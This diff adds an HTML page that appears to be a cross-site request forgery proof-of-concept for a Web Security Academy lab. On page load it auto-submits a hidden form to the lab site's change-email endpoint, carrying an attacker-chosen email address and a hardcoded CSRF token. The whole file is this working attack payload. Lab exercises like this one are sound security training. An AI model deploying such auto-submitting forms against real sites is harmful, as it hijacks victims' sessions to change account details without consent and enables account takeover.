@@ -1,0 +1,13 @@
+<html>
+    <body>
+        <h1>Hello World</h1>
+        <form action="https://0a6000500467213f80b5494100dd00ef.web-security-academy.net/my-account/change-email" method = "post" id="csrf-form">
+            <input type="hidden" name="email" value="dani1234@gmail.com">
+            <input type="hidden" name="csrf" value="6rqp3BPK9dffMvc64d2S08KGltQPxq3n">
+        </form>
+
+        <script>
+            document.getElementById("csrf-form").submit();
+        </script>
+    </body>
+</html>
